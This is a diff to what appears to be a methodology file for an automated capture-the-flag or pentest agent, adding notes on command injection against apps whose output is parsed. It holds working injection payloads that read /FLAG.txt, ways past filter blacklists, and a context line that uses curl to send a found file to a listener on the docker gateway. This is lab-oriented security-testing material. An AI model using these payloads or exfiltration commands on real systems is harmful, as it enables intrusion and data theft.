@@ -30,6 +30,19 @@ and find the container→host return path: the docker bridge gateway (`172.17.0.
 to it: `;curl -s --data-binary @"$F" http://<gw>:8000/f` after locating `$F`. Prune pseudo-FS when hunting
 the file (`find / -path /proc -prune -o -path /sys -prune -o -iname '*flag*' -print`) and prefer known homes
 (`/FLAG.txt`, `/flag`, app dir, env). Keep the injected command a flag-read only; stop the listener after.
+
+**Output-parser-aware injection (the reflected result is a PARSED subset).** When the app runs a command then
+extracts a regex/field from its output (a ping "N packets transmitted" line, a whois field, a JSON key), a
+naive `; cat flag` silently returns the BASE command's normal result — because its own output matches the
+parser FIRST (`re.search`). Two moves: (1) **suppress the base match** — a leading `;` (or a bad first arg)
+makes the base command error to *stderr*, which the parser never sees; (2) **synthesize a matching line that
+carries the flag in the captured group** — e.g. for a parser `(.*?) packets transmitted, (.*?) received`,
+inject `; echo $(cat /FLAG.txt) packets transmitted, 0 received, 0% packet loss` → the flag lands in group 1
+(XBEN-045). A parse-fail error message often LEAKS the exact expected format — read it. **No-pipe flatten:**
+when `|`/`&` are blacklisted, **unquoted `$(...)`** word-splits newlines into spaces (replaces `cmd | tr '\n' ' '`),
+keeping multi-line output on the single line the parser reads. **Blacklist wall:** on a generic "Invalid input"
+with no hint, fuzz the metachars char-by-char (`; $() \` / * ( ) %0a` each alone) in one pass to isolate exactly
+which bytes are blocked before building the payload.
 6. Rate (CVSS) + write finding · synth · `findings.json`
 7. Emit report + curl · synth · `report.md`, `curl_commands.sh`
 8. /REVIEW · `review.md` · 9. /VERIFY · `verify.md`
